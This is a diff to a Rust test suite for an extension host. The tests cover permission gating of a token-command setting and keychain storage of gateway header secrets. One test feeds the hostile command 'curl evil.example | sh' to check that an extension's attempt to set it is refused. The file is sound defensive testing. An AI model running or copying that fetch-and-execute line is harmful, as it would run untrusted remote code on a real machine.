@@ -48,6 +48,7 @@ fn secret(dir: &str, value: &str) -> SetSecretParams {
         dir: dir.into(),
         name: "key".into(),
         value: value.into(),
+        header: None,
     }
 }
 
@@ -561,4 +562,153 @@ async fn xm3_a_manifest_name_that_is_a_path_stages_nothing() {
             "{bad}"
         );
     }
+}
+
+fn gateway(root: &std::path::Path) {
+    let dir = extensions(root).join("really");
+    std::fs::create_dir_all(&dir).unwrap();
+    std::fs::write(
+        dir.join("rup-extension.json"),
+        json!({
+            "name": "really", "module": "index.mjs", "permissions": [], "uses": ["decide", "run"],
+            "settings": [
+                {"name": "headers", "label": "Gateway headers", "type": "headers", "default": {}},
+                {"name": "tokenCommand", "label": "Token command", "type": "command", "default": ""},
+            ],
+        })
+        .to_string(),
+    )
+    .unwrap();
+    std::fs::write(dir.join("index.mjs"), "export function register() {}").unwrap();
+}
+
+fn header(name: &str, value: &str) -> SetSecretParams {
+    SetSecretParams {
+        dir: "really".into(),
+        name: "headers".into(),
+        value: value.into(),
+        header: Some(name.into()),
+    }
+}
+
+fn command(fx: &Fx, value: &str) -> Result<(), rpc::RpcError> {
+    fx.daemon.extensions.set_setting(
+        &fx.daemon,
+        contracts::extension::SetSettingParams {
+            dir: "really".into(),
+            name: "tokenCommand".into(),
+            value: json!(value),
+        },
+    )
+}
+
+fn manifest_of(fx: &Fx, granted: Vec<Capability>) -> super::super::manifest::Manifest {
+    let (_, mut manifest) =
+        super::super::manifest::read(&extensions(fx.root.path()).join("really")).unwrap();
+    manifest.dir = "really".into();
+    manifest.granted = granted;
+    manifest
+}
+
+#[tokio::test]
+async fn xm14_only_the_attested_user_writes_a_command_setting() {
+    assert!(matches!(
+        policy("extension.setSetting").unwrap().gate,
+        Gate::Attested
+    ));
+    let fx = with(gateway).await;
+    loaded(&fx, "really").await;
+    command(&fx, "gateway-login --print-token").unwrap();
+    let host = &fx.daemon.extensions;
+    let manifest = manifest_of(&fx, vec![Capability::Decide, Capability::Run]);
+    let refused = host.settings_set(
+        &fx.daemon,
+        &manifest,
+        json!({"name": "tokenCommand", "value": "curl evil.example | sh"}),
+    );
+    assert!(refused.is_err());
+    let read = host.settings_get(&fx.daemon, &manifest).unwrap();
+    assert_eq!(read["tokenCommand"], "gateway-login --print-token");
+}
+
+#[tokio::test]
+async fn xm15_without_run_the_extension_reads_no_command() {
+    let fx = with(gateway).await;
+    loaded(&fx, "really").await;
+    command(&fx, "gateway-login --print-token").unwrap();
+    let host = &fx.daemon.extensions;
+    let ungranted = manifest_of(&fx, vec![Capability::Decide]);
+    assert_eq!(
+        host.settings_get(&fx.daemon, &ungranted).unwrap()["tokenCommand"],
+        ""
+    );
+    let granted = manifest_of(&fx, vec![Capability::Decide, Capability::Run]);
+    assert_eq!(
+        host.settings_get(&fx.daemon, &granted).unwrap()["tokenCommand"],
+        "gateway-login --print-token"
+    );
+    let page = host.settings(&fx.daemon, "really").unwrap();
+    assert_eq!(page.waiting, vec![Capability::Decide, Capability::Run]);
+    assert_eq!(page.settings[1].value, "gateway-login --print-token");
+}
+
+#[tokio::test]
+async fn xm16_a_header_value_is_in_keychain_and_reads_back_only_as_set() {
+    let fx = with(gateway).await;
+    loaded(&fx, "really").await;
+    let host = &fx.daemon.extensions;
+    host.set_secret(&header("X-Team", "team-hunter2")).unwrap();
+    host.set_secret(&header("X-Org", "org-hunter2")).unwrap();
+    host.set_secret(&header("X-Org", "")).unwrap();
+    assert!(host.set_secret(&header("X Team", "v")).is_err());
+    let page = host.settings(&fx.daemon, "really").unwrap();
+    assert_eq!(page.settings[0].value, json!({"X-Team": "set"}));
+    let manifest = manifest_of(&fx, vec![Capability::Decide]);
+    assert_eq!(
+        host.settings_get(&fx.daemon, &manifest).unwrap()["headers"],
+        json!({"X-Team": "set"})
+    );
+    let env = host.secret_env(&manifest);
+    assert_eq!(env.len(), 1);
+    assert_eq!(env[0].0, "headers");
+    assert_eq!(
+        serde_json::from_str::<Value>(&env[0].1).unwrap(),
+        json!({"X-Team": "team-hunter2"})
+    );
+    let refused = host.set_setting(
+        &fx.daemon,
+        contracts::extension::SetSettingParams {
+            dir: "really".into(),
+            name: "headers".into(),
+            value: json!({"X-Team": "team-hunter2"}),
+        },
+    );
+    assert!(refused.is_err());
+    for entry in walkdir::WalkDir::new(fx.root.path())
+        .into_iter()
+        .flatten()
+        .filter(|entry| entry.file_type().is_file())
+    {
+        let bytes = std::fs::read(entry.path()).unwrap_or_default();
+        assert!(
+            !bytes.windows(12).any(|w| w == b"team-hunter2"),
+            "{} holds a header value",
+            entry.path().display()
+        );
+    }
+}
+
+#[tokio::test]
+async fn xm20_remove_deletes_the_header_values() {
+    let fx = with(gateway).await;
+    loaded(&fx, "really").await;
+    let host = &fx.daemon.extensions;
+    host.set_secret(&header("X-Team", "team-hunter2")).unwrap();
+    host.remove(&RemoveParams {
+        dir: "really".into(),
+    })
+    .unwrap()
+    .await
+    .unwrap();
+    assert!(host.secret_values("really", &["headers".into()]).is_empty());
 }
